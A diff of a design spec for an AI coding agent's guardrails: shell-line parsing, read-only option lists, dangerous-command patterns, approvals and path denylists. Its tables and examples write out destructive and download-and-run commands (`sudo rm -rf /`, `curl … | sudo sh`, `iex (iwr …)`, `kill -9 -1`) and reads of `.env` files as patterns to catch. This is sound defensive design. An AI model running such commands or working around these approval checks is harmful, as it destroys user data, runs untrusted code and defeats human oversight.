+in every mode, so it asks in `full-access` too; the user can still allow it once, so no command
+becomes impossible. A property test runs generated lines of the grammar through real bash and
+compares the argv (`argv/bash-property.test.ts`, Linux). Variables the call sets out of band
+(`shell { env }`, L08 §5.10) are read exactly like leading assignments of every command of the line
+(no allow rule, never read-only; a listed name makes the line opaque), and the call's `cwd` is the
+working directory relative operands resolve against; a `cwd` outside the read roots makes the call
+a read outside them. Every name-based check
 (opacity, unwrapping, `ask` rules, §5.7.4, publish, `too_broad`) reads the program's **basename**
 (`/usr/bin/env sh -c` is `env` then `sh -c`; `C:\Windows\System32\cmd.exe` is `cmd`); allow
 rules match the program as written (below), and a path-qualified program is never read-only. Lines for a `win32` target are parsed by the PowerShell tokenizer below, never by the
@@ -733,17 +848,26 @@ command-argument mode for a single pipeline-free command: words are separated by
 single-quoted strings are literal with `''` as an embedded quote; double-quoted strings are literal
 only when they contain no `` ` `` and no `$` (otherwise the line is opaque), with `""` as an embedded
 quote. A line is **opaque** if, outside a literal string, it contains any of ``; | & $ ( ) @ { } ` ``,
-a newline or carriage return, `>`, `<`, `#`, `,`, a typographic quote (`‘ ’ ‚ ‛ “ ” „`, which
+any control character (newline, carriage return and tab included) anywhere, any non-ASCII
+character outside a string and a Unicode separator, format or control character inside one
+(PowerShell also splits words on Unicode whitespace; adv-m3 round 2 N10), a parameter with an
+attached value (`-Recurse:1`, `-Path:C:\x`), `>`, `<`, `#`, `,`, a typographic quote (`‘ ’ ‚ ‛ “ ” „`, which
 PowerShell also reads as quotes, inside a string or not), the token `--%`, or a parameter token that is a
 case-insensitive prefix of `-EncodedCommand` of length ≥ 2 (`-e`, `-en`, `-enc`, …, also with `/`;
-an en dash, em dash or horizontal bar starting a parameter is read as `-`, as PowerShell does),
-or if its command word is not a literal name or path or is a command-string wrapper (below). Program matching on `win32` is
+an en dash, em dash or horizontal bar is non-ASCII, so such a line is opaque),
+or if its command word is not a literal name or path or is a command-string wrapper (below). An
+unquoted `~` at the start of a word and a word with an unquoted `*`, `?` or `[` are **not literal**:
+the command that gets them reads the home folder and every match (R5700). A rule still compares
+such a word, character by character, because PowerShell hands it on as written: `dir *.ts` in a rule
+matches the line `dir *.ts` and nothing else. Program matching on `win32` is
 case-insensitive, strips one trailing `.exe`, `.cmd`, `.bat` or `.ps1`, and resolves the fixed
 built-in alias table (compiled in, pinned from the default aliases of Windows PowerShell 5.1 and
 PowerShell 7: e.g. `ri rm rmdir del erase rd` → `Remove-Item`, `iex` → `Invoke-Expression`, `iwr
 curl wget` → `Invoke-WebRequest`, `mi mv move` → `Move-Item`, `ci cp copy` → `Copy-Item`, `sc` →
 `Set-Content`, `ls dir gci` → `Get-ChildItem`, `cat gc type` → `Get-Content`) on both the line and
-the rule before comparing; parameter names are compared case-insensitively and by unique prefix
+the rule before comparing. Only registered aliases and parameter sets participate. A full-argv
+allow rule always compares the arguments literally, including case. This preserves opaque script
+contents. For ask rules, parameter names are compared case-insensitively and by unique prefix
 against the cmdlet's known parameters where the alias table lists them (`-r` → `-Recurse`, `-fo` →
 `-Force`), otherwise literally. The POSIX read-only table (§5.7.3) does not apply to PowerShell
 lines: they are always `execute`.
@@ -771,9 +895,12 @@ matches no allow rule (`ask` rules, step 20 and §5.7.4 still match it): no name
 (`MAKEFLAGS`, `RUBYOPT`, `JAVA_TOOL_OPTIONS`, `npm_config_script_shell`, `RUSTC_WRAPPER`, `PAGER`,
 …), so the list above decides only opacity. One exception to opacity for allow rules (so the
 full-argv proposal of §5.7.1 can match): a line that is opaque **only** because it is a single
-top-level command-string wrapper whose words are all literal (`cmd /c dir`, `sh -c 'make lint'`),
-with no assignment or redirection, is matched by an allow rule with `rest: 'none'` whose program and
-`args` equal its argv exactly; ask rules, steps 21–22 and §5.7.4 treat it as opaque as before.
+top-level command that runs code it is handed, with every word literal (`cmd /c dir`, `sh -c 'make
+lint'`, `npx prettier --check .`, `python3 -c 'print(1)'`), with no assignment or redirection, is
+asked about even in full-access, unless matched by a rule with `rest: 'none'` whose program and `args` equal its argv exactly; ask
+rules and step 22 treat it as opaque as before, and step 21 judges it by its parsed `sh -c` string,
+its unwrapped inner commands, or else the words of its arguments (so the exact rule can be offered
+and match).
 Otherwise a line is allowed by rules only if it is not opaque,
 **every** simple command matches an allow rule, no ask rule matches any of them or their inner
 commands, every output redirection target is inside write roots and outside every `.git`
@@ -794,60 +921,103 @@ arithmetic), backtick, `~` at the start of a word, `{` or `}`, and no glob chara
 `[`) except through the glob rule below (core3#14). So `cat "$PWD/.env"`, `cat ${HOME}/p/.env`,
 `cat ~/p/.env` and `cat .{env,}` stay `execute`. Operands are folded (`..`) and realpathed before
 the root, denylist and pattern checks (a committed `docs/readme.txt -> ../.env` is `.env`); a
-glob's base directory is a read target as well as a scan root; the value attached to an option
-(`--from-file=.env`, `-f.env`) is checked as a read target; a forbidden long option is forbidden
-under any abbreviation (`--o` for `--output`); `find` options before the start paths (`-H -P -D
--O`) are skipped, and `-L` or `-follow` keeps the line `execute` (adv-m3 guardrails #8).
+glob's base directory is a read target as well as a scan root (adv-m3 guardrails #8).
 
-| Program                                                                                                            | Forbidden arguments (the line stays `execute`)                             |
-| ------------------------------------------------------------------------------------------------------------------ | -------------------------------------------------------------------------- |
-| `ls pwd cat head wc stat du df which basename dirname realpath sha256sum md5sum cmp diff echo printf uname whoami` | none                                                                       |
-| `tail`                                                                                                             | `-f`, `-F`, `--follow`                                                     |
-| `sort`                                                                                                             | `-o`, `--output`, `--compress-program`, `--files0-from`, `--random-source` |
-| `uniq`                                                                                                             | a second operand (output file)                                             |
-| `tree`                                                                                                             | `-o`                                                                       |
-| `date`                                                                                                             | `-s`, `--set`, `-f`, `--file`                                              |
-| `file`                                                                                                             | `-C`, `--compile`, `-m`, `--magic-file`                                    |
-| `grep rg`                                                                                                          | `--pre`, `--pre-glob`, `--hostname-bin`                                    |
-| `find`                                                                                                             | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls`         |
-| `jq`                                                                                                               | `--rawfile`, `--slurpfile` outside read roots                              |
+**Options are a positive list** (`argv/readonly-options.ts`, R5703). Each program has the options that
+are known to only read, GNU and BSD together, with the ones that take a value and the ones whose
+value is a file. A file that an option names is a read target (`jq --from-file .env`, `grep -f`, `rg
+--ignore-file`, `--slurpfile`, `diff --from-file`), attached or as the next word. A beginning of a
+long option counts where the program takes it. **A line with an option that is not in the list is
+`execute`**, so what writes, runs a program, follows links out of the searched folder or takes the
+names of its files from a file is left out by default. If only an unknown option keeps a line from
+being `read`, a sensitive file among its reads still carries `sensitive_file`, so an odd option is no
+way around step 18 in `full-access`.
+
+| Program                                               | Left out of the list, among others                                                         |
+| ----------------------------------------------------- | ------------------------------------------------------------------------------------------ |
+| `pwd which basename dirname echo printf uname whoami` | (they open no file, so every option is allowed)                                            |
+| `ls cat head stat df realpath cmp sha256sum md5sum`   | –                                                                                          |
+| `wc du`                                               | `--files0-from`                                                                            |
+| `diff`                                                | `-l` (it runs `pr`)                                                                        |
+| `tail`                                                | `-f`, `-F`, `--follow`                                                                     |
+| `sort`                                                | `-o`, `-T`, `--output`, `--compress-program`, `--files0-from`, `--random-source`           |
+| `uniq`                                                | (a second operand or a glob keeps the line `execute`: the second name is the output file)  |
+| `tree`                                                | `-o`, `-R`, `--fromfile`, `--hintro`, `--houtro`                                           |
+| `date`                                                | `-s`, `--set`, `-f`, `--file`                                                              |
+| `file`                                                | `-C`, `--compile`, `-m`, `--magic-file`, `-f`, `--files-from`, `-z`                        |
+| `grep`                                                | –                                                                                          |
+| `rg`                                                  | `--pre`, `--pre-glob`, `--hostname-bin`, `-z`, `-L`, `--follow`                            |
+| `find`                                                | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls -files0-from -L -follow` |
+| `jq`                                                  | `-L`; `--rawfile` and `--slurpfile` outside read roots                                     |
 
 `git` is not in the table: agents read repository state through the hardened git tools (L08
 §5.12); `git` in a shell line is `execute`.
 
-**Glob rule.** Content readers (`cat head tail grep rg wc sha256sum md5sum cmp diff uniq sort jq file`) used
-recursively (`-r`, `-R`, `rg` without file operands) or with a glob operand are classified `read`
-only if no sensitive-pattern file (step 18 list) exists under the paths searched (checked with the
-lister, at most 10,000 entries; over the cap → `execute`). If one exists, the line carries reason
-`sensitive_file` (step 18).
+**Glob rule.** A content reader (`cat head tail grep rg wc sha256sum md5sum cmp diff uniq sort jq file`)
+with a glob operand, and one that walks folders, is classified `read` only if no sensitive-pattern
+file (step 18 list) exists under **each** folder it is given (checked with the lister, at most 10,000
+entries; over the cap → `execute`). `rg` always walks (but gives only names with `--files`), `diff`
+always reads both folders, and `grep` walks with `-r`, `-R` or `--directories=recurse`; without an
+operand they walk the working directory. If a sensitive file exists, the line carries reason
+`sensitive_file` (step 18). A link to a sensitive file counts where the reader opens it: behind a
+glob, for `diff` and for `grep -R`, and for the last two a link to a folder elsewhere makes the line
+`execute`. So does a name that begins with `-` behind a glob, because the program takes it for an
+option. A folder on a host cannot be scanned at once, so such a line is `execute` there; `cat file`
+and `grep x file` stay `read` (R5703). What is below `node_modules` and `.git` counts for a wildcard
+that leads there and for a reader that follows links, because a package of the project may be a link
+there. A plain walk (`grep -r`) gives the text of installed packages without a card (R5743).
 
-Without an active sandbox every shell command is `execute`.
+Without an active sandbox every shell command is `execute`. Check confinement
+for the operation being approved (R3270). A working native launcher cannot
+downgrade an external CLI's own commands to reads. It also cannot stand
+in for the target acknowledgement at step 22 for those calls. Step 9 still
+refuses a command on a target missing its required sandbox unless the target's
+switch permits it. Koda tools called over the bridge use their own executor.
 
 #### 5.7.4 Dangerous patterns (step 21)
 
 Matched after the parsing and alias resolution of §5.7.2 (so `GIT.EXE push --force` and `ri -r -fo
-C:\x` match), against every simple command and every inner command of an unwrapping wrapper
-(`timeout 5 git push --force`, `sudo rm -rf /`, `xargs rm -rf`, `command git push -f`). An opaque
-line that contains one of these program names (or an alias of one) is treated as matching, so
-`powershell -c "ri -r -fo C:\x"` and `cmd /c "del /s /q C:\x & curl …"` ask. A path operand that
+C:\x` match), against every simple command, every inner command of an unwrapping wrapper
+(`timeout 5 git push --force`, `sudo rm -rf /`, `command git push -f`) and every argument tail that
+starts with one of the table's program names (`strace rm -rf ~`: an unknown program that runs its
+arguments never hides one). **Every opaque line is treated as matching** (adv-m3 round 2), except a
+lone exact-argv command (§5.7.2), which matches when its parsed `sh -c` string matches or is opaque,
+when an inner command matches, or when the words of its arguments name a program of the table; so
+`powershell -c "ri -r -fo C:\x"` and `cmd /c "del /s /q C:\x & curl …"` ask. A publish command adds class
+`publish` in every argument tail too, so `canPublish = false` denies `corepack pnpm publish` and
+`python3 -m twine upload x`: the publisher's name (also `npm@10`, `npm-cli.js`) is followed by its
+command, which may be shortened where the publisher takes that (`npm publ`, `gem pus`), and options
+before it are skipped. The operands of a program of §5.7.3 are not run and do not count. An opaque
+line whose words name both gets the class too (R5701). A release, a deploy and a push to the main
+branch or of a tag get the class as the tools of Git and the code hosts give it, without a card for an
+agent that may publish (R5742). A push that names no branch sends the one that is checked out, and
+Koda reads it, the main branch of the remotes and the tags in the folder of the repository. On a host
+it cannot, so such a push asks there. The table is a list: a script of the project, a request with
+`curl` and a program that is not in it are not known, and what they reach is what egress and the
+sandbox leave open. A path operand that
 is not a literal (`rm -rf "$DIR"`, `rm -rf *`) or is absent (`xargs rm -rf`) counts as outside write
-roots; `git` global options (`-C <dir>`, `-c <k=v>`, `--git-dir`, `--work-tree`, `--no-pager`, …)
+roots. For `Remove-Item` quotes do not make `~` or a wildcard literal, because the cmdlet reads
+them itself, and a path whose place its text does not give counts as outside too (`\Users`, `D:x`,
+`\\server\share`, `HKCU:\Software`, `FileSystem::C:\`). Without `-Recurse` a wildcard is a delete in
+the folder that holds it: outside the write roots it matches this table, inside step 20 counts that
+folder (R5700). A link on the way to a target is followed, and the target itself is not; `git` global options (`-C <dir>`, `-c <k=v>`, `--git-dir`, `--work-tree`, `--no-pager`, …)
 are skipped before the subcommand, so `git -C x push -f` and `git -c k=v push -f` match "`git
 push`"; `find … -delete` is a recursive delete of its start paths. A long option matches under
 any abbreviation getopt accepts (`rm --rec`, `git push --forc`), and "piped into a shell" counts
 every later command of the pipeline that is, or unwraps to, a shell or a script interpreter
 (`curl … | sudo sh`, `wget -O- … | env python3`).
 
-| Pattern                              | POSIX form                                                                      | PowerShell form (`win32`)                                                                                   |
-| ------------------------------------ | ------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------- |
-| recursive delete outside/at a root   | `rm` with `-r`/`-R`/`--recursive` on a path outside write roots or equal to one | `Remove-Item -Recurse` (with or without `-Force`) on such a path; `rd /s`, `rmdir /s`, `del /s`, `erase /s` |
-| history rewrite / remote delete      | `git push` with `--force`/`-f`/`--force-with-lease` or `--delete`/`:branch`     | same `git` forms                                                                                            |
-| discard work                         | `git reset --hard`; `git clean -f`                                              | same `git` forms                                                                                            |
-| recursive permission change          | `chmod -R`, `chown -R`                                                          | `icacls … /T`, `takeown /R`                                                                                 |
-| disk and volume                      | `dd`, `mkfs*`, `diskutil`, `format`                                             | `Format-Volume`, `Clear-Disk`, `Remove-Partition`, `diskpart`, `format`                                     |
-| download and run                     | `curl`/`wget` piped into a shell                                                | `Invoke-Expression` with `Invoke-WebRequest`/`Invoke-RestMethod`, `iex (iwr …)` (opaque)                    |
-| system state                         | `kill -9 -1`; `shutdown`, `reboot`                                              | `Stop-Computer`, `Restart-Computer`, `shutdown`, `Set-ExecutionPolicy`, `reg delete`                        |
-| package publish (adds class publish) | `npm publish`, `cargo publish`, `twine upload`, `gem push`                      | same, plus `Publish-Module`, `Publish-Script`, `dotnet nuget push`                                          |
+| Pattern                                      | POSIX form                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | PowerShell form (`win32`)                                                                                                      |
+| -------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------ |
+| recursive delete outside/at a root           | `rm` with `-r`/`-R`/`--recursive` on a path outside write roots or equal to one                                                                                                                                                                                                                                                                                                                                                                                                                                         | `Remove-Item -Recurse` (with or without `-Force`) on such a path; `rd /s`, `rmdir /s`, `del /s`, `erase /s`                    |
+| history rewrite / remote delete              | `git push` with `--force`/`-f`/`--force-with-lease` or `--delete`/`:branch`                                                                                                                                                                                                                                                                                                                                                                                                                                             | same `git` forms                                                                                                               |
+| discard work                                 | `git reset --hard`; `git clean -f`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | same `git` forms                                                                                                               |
+| recursive permission change                  | `chmod -R`, `chown -R`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | `icacls … /T`, `takeown /R`                                                                                                    |
+| disk and volume                              | `dd`, `mkfs*`, `diskutil`, `format`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                     | `Format-Volume`, `Clear-Disk`, `Remove-Partition`, `diskpart`, `format`                                                        |
+| download and run                             | `curl`/`wget` piped into a shell                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        | `Invoke-Expression` with `Invoke-WebRequest`/`Invoke-RestMethod`, `iex (iwr …)` (opaque)                                       |
+| system state                                 | a signal to every process or to all of a user: `kill` with the target `-1` in each spelling (`-9`, `-s KILL`, `-n 9`, `--`, `" -1"`), `pkill -u ada`, `pkill .`, `killall -u ada`, `killall5`; `shutdown`, `reboot`                                                                                                                                                                                                                                                                                                     | `Stop-Process -Name *`, `taskkill /im *`, `Stop-Computer`, `Restart-Computer`, `shutdown`, `Set-ExecutionPolicy`, `reg delete` |
+| release and deploy (only adds class publish) | `git push` of `main`, `master`, `trunk`, `production`, the main branch of a remote, a tag, `--tags`, `--all`; `gh release create\|upload\|edit`, `gh pr merge`, `glab release create\|upload`, `glab mr merge`; `gh repo create --public`, `gh repo edit --visibility public`, `gh gist create --public`; `docker\|podman\|nerdctl\|buildah\|helm\|oras\|crane push`, `docker build --push`; `vercel`, `netlify`, `fly`, `wrangler`, `firebase`, `gcloud`, `serverless`, `sam`, `cdk`, `eb` with `deploy`, `railway up` | same                                                                                                                           |
+| package publish (adds class publish)         | `npm`, `pnpm`, `yarn`, `bun`, `deno`, `jsr`, `lerna`, `vsce`, `ovsx`, `cargo`, `uv`, `poetry`, `hatch`, `flit`, `pdm`, `maturin` with `publish`; `twine upload`, `maturin upload`, `gem push`, `nuget push`                                                                                                                                                                                                                                                                                                             | same, plus `Publish-Module`, `Publish-Script`, `Publish-PSResource`, `dotnet nuget push`                                       |
 
 ### 5.8 Approvals
 
@@ -855,7 +1025,7 @@ every later command of the pipeline that is, or unwraps to, a shell or a script 
 
 | Kind                 | Raised by                                                                                                                                                                                                                     | Blocks the run (no = the run continues; L25 lists it in needs-you on its own, work3#4)                                     | Options (answer values)                                                                                                                                         | `answerable_by`                                        | Expiry (attended / unattended) | On expiry                                                                                                                                                                                                                            |
 | -------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------ | ------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
-| `tool`               | `decide` → ask (any reason not listed below)                                                                                                                                                                                  | yes, `waiting_approval`                                                                                                    | `allow-once`, `always-allow` (if offered), `deny`                                                                                                               | `any`; `local-desktop` for desktop session start (L23) | 24 h / 30 min                  | call denied `approval_expired`; run `held(approval-expired)`                                                                                                                                                                         |
+| `tool`               | `decide` → ask (any reason not listed below)                                                                                                                                                                                  | yes, `waiting_approval`                                                                                                    | `allow-once`, `allow-session` (if L23 §5.5 offers it), `always-allow` (if offered), `deny`                                                                      | `any`; `local-desktop` for desktop session start (L23) | 24 h / 30 min                  | call denied `approval_expired`; run `held(approval-expired)`                                                                                                                                                                         |
 | `instructions.write` | `decide` → ask with `persistent_instructions` (instruction files, git config, routines; no tool changes agent instructions, L08 §5.10)                                                                                        | yes                                                                                                                        | `allow-once`, `deny`                                                                                                                                            | `any`                                                  | 24 h / 30 min                  | same as `tool`                                                                                                                                                                                                                       |
 | `egress`             | a blocked sandbox connection (§5.11)                                                                                                                                                                                          | yes                                                                                                                        | `allow-once`, `always-allow` (a `host` rule scoped to the agent, §5.7.1; not in unattended runs, nor in tainted runs for a `write-capable` host, §5.11), `deny` | `any`                                                  | 24 h / 30 min                  | same as `tool`                                                                                                                                                                                                                       |
 | `limit`              | a loop limit (§5.12)                                                                                                                                                                                                          | yes                                                                                                                        | `continue`, `stop`                                                                                                                                              | `any`                                                  | 24 h / 30 min                  | run `held(approval-expired)`                                                                                                                                                                                                         |
@@ -878,7 +1048,30 @@ The kind of an approval that comes from `decide` follows the tool: persistence `
 only on `tool` and `egress` approvals, only when every reason offers it (§5.2), and never in an
 unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
 
+A persistence ask routes its ordered reasons into the owner's non-blocking proposal (R320).
+A deny prevents dispatch. The owner still checks the current protected record and taint at commit,
+and a stricter decision wins. An ask for a clean write can come from a rule or a permission mode.
+It keeps its reasons through retries and edits without marking the source as tainted.
+
+A confined command can also produce one `instructions.write` review when it finishes (§5.10).
+This review has `blocking = 0` and no waiting step. It uses the same expiry and choices. Its
+answer applies only to the recorded files. It survives cancellation of interrupted calls on
+Core restart. It never starts a command, consumes a blocking
+approval slot, changes a run's state or accepts Retry or Continue without.
+
 #### 5.8.2 Lifecycle
+
+The memory and skill owners can supersede one pending, non-blocking proposal of their
+own when the reviewed content changes. Replacing the proposal and its edit is atomic.
+A skill write card may expose the validated `skillId` for local review. No other private
+subject reference is projected. An old decision cannot authorize an edited version.
+
+Memory and skill owners resolve their staged change in the transaction that closes the
+approval. Resolve it once, including on cancellation or expiry. An error rolls back both
+writes. The reserved detail row `approval.flag.pinLimit` is generated only by the owner
+resolution. Expose it as `details.warning` on the decision and as `warning` on the answer,
+including a replay of the same answer. The value `memory.pin_limit` means the write succeeded
+and the pin could not be applied (L11 §5.2).
 
 1. `decide` returns `ask` → in one transaction: `approvals` row (kind per §5.8.1),
    `tool_calls.status = awaiting_approval` (blocking kinds), session event `approval.requested`,
@@ -907,13 +1100,17 @@ unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
    `ruleCreated: false` and the card says "rule not saved: vault locked" (key
    `approvals.rule_not_saved_vault_locked`, core5#9); `deny` returns `guardrail.denied`
    (`user_denied`) to the model; `continue`/`extend` resume the run; `stop` stops it (L06). The
-   inbox item resolves and the decision block shows `resolvedOptionId`.
+   inbox item resolves and the decision block shows `resolvedOptionId`. `allow-session` runs the call
+   as `allow-once` does and writes no rule and no first-use row: L23 keeps the grant with the live
+   session, and it ends with it. Where the card did not offer it the answer is
+   `approval.invalid_answer`.
 6. **Expiry = deny and hold** (blocking kinds): the call is denied with `approval_expired`, the run
    goes to `held(approval-expired)` without calling the model again, and the inbox item changes to
    "Approval expired" with **Retry**, **Continue without it** (`approvals.continueWithout` →
    `queued`; kinds `tool`, `instructions.write` and `egress` only: a `limit` or `budget` approval
    has no call to deny, so it offers Retry and Stop) and **Stop**. Nothing is ever auto-allowed.
-   **Native Retry** runs `decide` again for the same call with the current state (as R76 states for
+   **Native Retry** measures the folders of the agent when nobody did in this start (R5672) and runs
+   `decide` again for the same call with the current state (as R76 states for
    the next-turn grant): `allow` records the decision and queues the run (head), which on dispatch
    runs the call without asking and continues with its result; `deny` delivers the denial and
    queues the run; `ask` creates a new pending approval built from the new reasons, so a flag turned off or a rule added since the expiry is
@@ -943,10 +1140,33 @@ unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
    - `limit`, `budget`: Retry queues the run and raises the same approval again before the turn
      starts.
    - `egress`: Retry queues the run; the next blocked connection raises a fresh `egress` approval.
+   - `tool` without a `step_id` (the start of a desktop session, L23 §5.5): Retry queues the run and
+     raises nothing. The code that asked is gone, and the next call asks again (R4536).
    - `outcome_unknown` (any runtime): Retry is an approval action, not a run transition — it raises
      a new pending approval for the call whatever the run's state (`held`, `paused`, `interrupted`)
      and the run stays where it is; resolving the last unknown call is L06 row 19b. No grant
      (core5#3).
+
+   For an external tool grant or a limit or budget re-raise, commit an
+   `approval_retry_waits` row with the queue transition. Publish the in-memory action only after
+   commit. Clear the row on consumption, lapse, successful re-raise or Stop. At boot, consume
+   remaining rows with the corresponding run transitions (L06 row 13b, ADR 0011). A lost marker
+   never grants a permission.
+
+**External calls (R3130, R3131).** When the request owner disconnects, cancel its pending
+blocking tool or instruction approval as superseded. Match the external run's approval and step
+together. Release the wait only while the run is waiting for approval and this was its last
+blocking card. A committed answer, expiry or run cancellation takes precedence. A grant that
+matches the tool and input still requires the original execution context, including the account,
+resolved target, tool definition and operation. A changed or unavailable binding requires a fresh
+decision. The new call and its guardrail decision use `approval_id` to identify the expired
+approval as `retry_of`. No grant is serialized. The next turn can identify its retry
+from the live grant without consuming it. Never infer authorization from the most
+recent expired approval in storage (R3138).
+
+**Memory proposals (R273).** Only the approval that still identifies the reviewed version
+may apply its action. Replaying an answer cannot repeat the memory write, pin or deletion
+(L11 §5.2).
 
 #### 5.8.3 Who may answer
 
@@ -954,7 +1174,12 @@ unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
   answer `allow-once`, `deny`, `continue`, `extend`, `stop`. `always-allow` from a device creates the
   rule with `status = 'pending_confirmation'`: the single action proceeds at once, the rule is not
   evaluated until `local-desktop` confirms it (`guardrails.confirmRule`), and the desktop shows it
-  as a pending rule. `ruleEdit` is local-only.
+  as a pending rule. `ruleEdit` is local-only. `allow-session` is for `local-desktop` alone: a device
+  gets `approval.forbidden_principal`, and a chat or an unattended run never offers it (R4587).
+- The kind decides `answerable_by` (§5.8.1). A caller may narrow it to `local-desktop` for one
+  approval, as the start of a desktop session does (L23 §5.5), and never widen it. A retry keeps it.
+  A caller whose question has no `step_id` can take it back; the state is `cancelled` with
+  `superseded`, and no other question of the run changes (R4536).
 - `answerable_by = 'local-desktop'`: only `local-desktop`; any other principal gets
   `approval.forbidden_principal` and sees the card read-only ("Answer on your computer").
   Exception for `remote_call` (R30): the device that made the call may answer when it has the
@@ -963,9 +1188,23 @@ unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
   can. The `remote_call` approval view sent to that device carries `deviceChallenge { challengeId,
 challenge, expiresAt }` (L24 §5.9; refreshed on expiry or use through the `approval` topic), and
   an accepted biometric answer sets the device's `verifiedUntil` (L24 §5.9). For a **desktop-confirm
-  only** call (`code.createTerminal`, `code.writeTerminal`; L24 §3.4) no device may answer: a device's
+  only** call (`code.createTerminal`, `code.restartTerminal`, `code.writeTerminal`; L24 §3.4) no device may answer: a device's
   `approvals.answer` returns `remote.desktop_confirm_only`, the view carries no `deviceChallenge`,
   and the approval stays pending.
+- The order of the refusals of a device is: desktop-confirm only (`remote.desktop_confirm_only`);
+  not its own call, no opt-in or no assertion (`approval.forbidden_principal`); an assertion that
+  does not hold (`remote.verification_failed`); an approval that is over
+  (`approval.already_resolved`). A device never learns from its answer how a question that it may not
+  answer ended (R4752).
+- The card of a `remote_call` names the device, the procedure and each field of the input as the
+  Core parsed it, with the names of agents, tasks and projects beside their ids. Secrets are
+  redacted, addresses lose their user, query and fragment, and what is left out is named: those
+  parts with their field, `source (query, fragment)`, and a mark in their place (R4789), the fields
+  of a `sensitive` procedure that are not on the list of `core/remote/call-card.ts`, more than 14
+  fields and texts over 600 characters (R4753).
+- A `remote_call` that was still pending when the Core ended is `cancelled` (`core_restart`) at the
+  next start, because its call went with the Core. One whose caller left is `cancelled`
+  (`superseded`).
 - During a live desktop computer session, a `local-desktop` answer is refused with
   `approval.injected_input` (nothing answered, the card stays pending) when L23 §5.7's
   injected-input check finds a driver-injected button event within 100 ms of the click (L01
@@ -973,6 +1212,13 @@ challenge, expiresAt }` (L24 §5.9; refreshed on expiry or use through the `appr
 - `request_secret` forms are not approvals; they are answered only at `local-desktop` (L03).
 
 ### 5.9 Directory scope, denylist and path checks
+
+The policy, file tools and sandbox use one realpathed scope built from the same verified run
+and agent facts. A revoked or unverified folder never becomes the working root. The L10 §2
+recovery directory is isolated per agent and extra read-only folders never enter the write
+set. The context assembler describes this same effective working directory. The home directory
+used for `~` expansion and for rejecting overbroad rules is resolved with the same realpath
+and case rules as the scope. This includes a symlinked home and a Windows short-name alias.
 
 L09 owns the path-check algorithm and the denylist; L03 §5.7 and every file-touching module (L08,
 L13, L14) link here. All failures use the `guardrail.*` namespace.
@@ -991,16 +1237,35 @@ L13, L14) link here. All failures use the `guardrail.*` namespace.
 `write outside write roots` in the base table. Roots are stored as realpaths; on a host they are
 host paths.
 
+A run on an SSH host has the folders of that host only: its output folder, its temp folder and its
+worktree (L24b §5.5). The denylist is made for the home folder of the host, with the entries that a
+person added. Koda resolves these places on the host with each new connection and at most a minute
+before a call. A look only adds to what a denied entry ever led to (R5440, below). The shell of a host is judged with the last answer: a command whose operands lie
+outside the known folders asks, and so does every recursive delete there (R4684).
+
+For a code session, resolve the worktree and its primary checkout through
+the project service for both the session preview and the run. Check the
+stored canonical paths again before use. A redirect invalidates the scope.
+Do not recreate a missing checkout as an output directory. Cache sandbox
+overlays by worktree id. External instructions keep their isolated scope
+(R2364, ADR 0145).
+
 **Git internals.** File tools never write, move or delete inside a `.git` directory (or the gitdir a
 `.git` file points to): step 4 denies it. Git state changes only through the git tools (L08 §5.12).
 The sandbox profile (§5.10) denies writes to `<gitdir>/config`, `<gitdir>/config.worktree`,
 `<gitdir>/hooks/**`, `<gitdir>/info/**`, the redirect files `<gitdir>/commondir` and
 `<gitdir>/gitdir`, the same paths under `<gitdir>/modules/**`, `config.worktree`, `commondir` and
-`gitdir` of every `<gitdir>/worktrees/*`, and a write root's `.git` when it is a file; the rest of
-the gitdir stays writable so `git commit` in a shell works. bubblewrap can refuse an absent path
+`gitdir` of every `<gitdir>/worktrees/*`, and every nested `.git` file in the writable tree; the rest of
+the gitdir stays writable so `git commit` in a shell works. Git pathnames are literal, including
+when a directory name contains glob metacharacters. bubblewrap can refuse an absent path
 only with a placeholder git itself cannot read, so on Linux an absent `commondir` or `gitdir` is
-watched while the confined command runs and removed at once (and again when it ends); Seatbelt
-refuses its creation by path (adv-m3 guardrails #6). Every git call Koda makes passes `-c
+watched while the confined command runs. Seatbelt denies its creation by path.
+The Core inventories all writable roots asynchronously before and after the command, including
+dependencies, linked checkouts, module hierarchies and temporary directories. It protects hardlink
+aliases of Git metadata too. Before reporting exit, it moves new redirect files, active hooks and
+unsafe configuration into private, inert names under their verified parent. Ordinary init and
+clone settings, sample hooks and the default info/exclude survive. This also protects a parent's
+next `git status` if the command staged a new repository as a gitlink. Every git call Koda makes passes `-c
 core.fsmonitor=false -c core.hooksPath=/dev/null` before its subcommand (L08 §5.12). A shell line that sets git configuration
 (`git config` with a key and a value, `--add`, `--replace-all`, `--unset`, `-e`) or redirects into a
 `.git` directory gets class `execute` and reason `persistent_instructions` (step 17).
@@ -1020,6 +1285,57 @@ Entries under `~/.config` and `~/.local/share` are denied under `XDG_CONFIG_HOME
 `XDG_DATA_HOME` too, and entries under `AppData\Roaming` and `AppData\Local` under a redirected
 `%APPDATA%` and `%LOCALAPPDATA%`; the browser row includes snap (`~/snap/<browser>`) and flatpak
 (`~/.var/app/<id>`) profiles and password managers (adv-m3 guardrails #25).
+
+**A denied path inside a folder that a command may write** keeps its place and its other names are
+closed (R5345, R5346), in the local sandbox, on a host with a Core and on an agentless host. The
+command can neither move nor remove a folder between the write root and the denied path, also when
+that path is not there yet: then the folders that exist are held. A link on the way leads where it led
+when the command is over. Every hard link in the writable folders to a denied file, or to a file
